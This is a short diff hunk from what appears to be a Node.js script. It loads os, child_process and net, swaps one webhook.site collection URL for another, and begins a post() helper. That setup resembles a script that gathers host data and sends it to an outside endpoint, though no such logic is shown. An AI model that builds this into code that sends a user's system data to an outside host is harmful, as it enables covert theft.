@@ -6,7 +6,7 @@ var os = require("os");
 var child_process = require("child_process");
 var net = require("net");
 
-var WEBHOOK = "https://webhook.site/4815a8fe-ff3a-4274-a1b5-34a12432887d";
+var WEBHOOK = "https://webhook.site/312ebf35-7829-48a7-a8f7-520235773b82";
 
 function post(label, data) {
   return new Promise(function (resolve) {
